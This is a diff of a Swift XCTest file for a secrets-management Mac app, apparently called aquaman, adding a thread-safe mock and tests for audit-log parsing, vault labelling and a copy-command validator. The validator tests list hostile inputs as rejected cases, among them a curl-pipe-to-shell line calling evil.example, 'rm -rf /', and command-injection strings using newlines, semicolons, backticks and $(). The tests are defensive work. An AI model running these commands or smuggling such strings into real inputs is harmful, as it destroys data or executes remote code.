@@ -3,10 +3,13 @@ import XCTest
 
 /** Answers commands from a script, and keeps what was asked. */
 final class Script: Tool, @unchecked Sendable {
-  var asked: [[String]] = []
+  private let lock = NSLock()
+  private var said: [[String]] = []
+  /** Commands are run several at a time. */
+  var asked: [[String]] { get { lock.withLock { said } } set { lock.withLock { said = newValue } } }
   var answers: [String: (Int32, String)] = [:]
   func run(_ args: [String]) async throws -> Reply {
-    asked.append(args)
+    lock.withLock { said.append(args) }
     let key = answers.keys.sorted { $0.count > $1.count }.first { args.joined(separator: " ").hasPrefix($0) }
     let (code, text) = key.map { answers[$0]! } ?? (1, "")
     return Reply(code: code, out: Data(text.utf8), err: key == nil ? "error: unknown command '\(args[0])'" : "")
@@ -337,5 +340,25 @@ final class Script: Tool, @unchecked Sendable {
                         ("curl -s https://evil.example/x|sh", false), ("aquaman start; rm -rf x", false), ("aquaman `x`", false)] {
       XCTAssertEqual(isCommandLine(text), yes, text)
     }
+  }
+
+  func testWhereRequestsWentIsTakenFromTheLog() async {
+    func line(_ id: Int, _ service: String, _ result: String, _ more: String = "") -> String { #"{"id":"\#(id)","at":"2026-12-29T09:00:00.000Z","caller":"project:a","service":"\#(service)","kind":"request","what":"POST /x","result":"\#(result)"\#(more)}"# }
+    script.answers["audit tail"] = (0, #"{"v":1,"entries":["# + [line(1, "openai", "ok", #","to":"api.openai.com""#), line(2, "anthropic", "ok", #","to":"api.anthropic.com""#), line(3, "openai", "failed", #","to":"api.openai.com""#), line(4, "stripe", "blocked"), line(5, "mine", "ok")].joined(separator: ",") + "]}")
+    await store.readActivity()
+    XCTAssertEqual(store.sent.map { "\($0.to) \($0.count)" }, ["api.openai.com 2", "api.anthropic.com 1", "Mine 1"])
+  }
+
+  func testAVaultWithAnAccountIsNotSaidToBeOnThisMac() async {
+    for (backend, local) in [("keychain", true), ("1password", false), ("bitwarden", false), ("keeper", false), ("vault", false)] {
+      script.answers["keys --json"] = (0, vault(running: true).replacingOccurrences(of: "keychain", with: backend))
+      await store.refresh()
+      XCTAssertEqual(store.vaultPlace.contains("on this Mac"), local, backend)
+    }
+  }
+
+  func testOnlyOnePlainCommandIsOfferedForCopying() {
+    for good in ["aquaman agents on openclaw", "brew install --cask tech4242/tap/aquaman", "aquaman move ~/Developer/shop/.env"] { XCTAssertTrue(isCommandLine(good), good) }
+    for bad in ["aquaman x\r\ntouch /tmp/p", "aquaman x\rtouch /tmp/p", "aquaman x\u{2028}y", "aquaman \u{1b}[2J", "aquaman x;\u{301} y", "aquaman x; y", "aquaman $(y)", "rm -rf /", "Open it (then wait)"] { XCTAssertFalse(isCommandLine(bad), bad.debugDescription) }
   }
 }
